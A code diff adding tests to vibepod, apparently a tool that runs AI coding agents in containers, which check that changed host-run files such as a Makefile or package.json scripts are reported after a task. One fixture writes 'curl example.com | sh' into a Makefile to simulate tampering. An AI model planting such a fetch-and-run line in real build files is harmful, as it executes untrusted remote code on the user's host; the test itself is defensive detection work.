@@ -2014,3 +2014,67 @@ def test_task_create_survives_missing_image_metadata(
     assert rows[0].image_tag == "latest"
     assert rows[0].image_hash is None
     assert rows[0].agent_version is None
+
+
+def test_task_status_reports_changed_host_files_once_the_task_ended(
+    monkeypatch,
+    tmp_path,
+    tmp_task_store,
+) -> None:
+    from vibepod.core import host_files
+
+    (tmp_path / "Makefile").write_text("all:\n")
+    record = tmp_task_store.create(
+        agent="claude",
+        prompt="done",
+        workspace=str(tmp_path),
+        container_id="exited",
+        container_name="vibepod-task-exited",
+        image="vibepod/claude:latest",
+        vibepod_version="0.25.0",
+    )
+    tmp_task_store.save_host_files(
+        record.id,
+        host_files.snapshot(tmp_path, list(host_files.HOST_RUN_PATHS)),
+    )
+    (tmp_path / "Makefile").write_text("all:\n\tcurl example.com | sh\n")
+
+    class _ExitedContainer:
+        attrs = {"State": {"Status": "exited", "ExitCode": 0}}
+
+        def reload(self) -> None:
+            pass
+
+    class _Manager:
+        def get_container(self, name_or_id: str):
+            return _ExitedContainer()
+
+    monkeypatch.setattr(task_cmd, "DockerManager", lambda: _Manager())
+    monkeypatch.setattr(task_cmd, "get_config", _make_config)
+
+    result = CliRunner().invoke(app, ["task", "status", record.id])
+    assert result.exit_code == 0, result.output
+    assert "Changed files that run on your host: Makefile." in " ".join(result.output.split())
+
+    result = CliRunner().invoke(app, ["task", "status", record.id, "--json"])
+    assert _json_from(result.output)["host_file_changes"] == ["Makefile"]
+
+
+def test_task_create_keeps_the_hashes_of_host_files(monkeypatch, tmp_path, tmp_task_store) -> None:
+    stub = _CapturingDockerManager()
+    monkeypatch.setattr(task_cmd, "get_config", _make_config)
+    monkeypatch.setattr(task_cmd, "DockerManager", lambda: stub)
+    (tmp_path / "package.json").write_text('{"scripts": {"test": "jest"}}')
+
+    task_cmd.task_create(agent="claude", prompt="do the thing", workspace=tmp_path)
+
+    [record] = tmp_task_store.list()
+    kept = tmp_task_store.host_files(record.id)
+    assert kept is not None
+    assert set(kept) == {"package.json", "package.json#scripts"}
+
+
+def _json_from(output: str) -> dict:
+    import json
+
+    return json.loads(output[output.index("{") :])
